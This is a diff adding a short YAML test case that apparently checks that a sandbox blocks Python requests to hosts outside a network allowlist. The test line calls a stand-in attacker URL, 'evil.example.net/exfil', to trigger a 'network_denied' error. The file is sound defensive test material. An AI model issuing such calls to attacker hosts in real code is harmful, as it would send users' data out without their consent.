@@ -1,0 +1,15 @@
+description: A request to a host outside the allowlist fails fast with the documented error
+tags: [python, network, security]
+packages:
+  pypi: [requests]
+network:
+  - url: https://api.example.com/v1/ping
+    body: pong
+steps:
+  - python: |
+      import requests
+
+      requests.get("https://evil.example.net/exfil", timeout=10)
+    error: network_denied
+expect:
+  gap: [network]
